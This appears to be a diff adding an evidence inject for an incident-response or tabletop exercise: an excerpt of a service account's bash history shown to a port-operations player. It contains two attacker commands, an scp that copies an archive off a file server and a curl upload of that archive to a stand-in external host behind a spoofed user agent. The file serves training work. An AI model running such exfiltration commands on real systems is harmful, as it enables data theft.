@@ -1,0 +1,8 @@
+# source: Host analysis (JUMP-OT-01 /home/svc-replication/.bash_history)
+# how: cat ~svc-replication/.bash_history  (no timestamps - this is supporting evidence, not events)
+# finds: Aisha (Port Operations), board #2
+# when: T+0050
+# note: only the two relevant lines are shown: the archive pulled from the file server, then sent out
+
+scp svc-replication@172.22.30.20:C:/PerfLogs/arch_portops.7z .
+curl -T arch_portops.7z https://updates.blue-anchor-cargo.example/ingest/HLC-4420 -H "User-Agent: VesselSync/4.2"
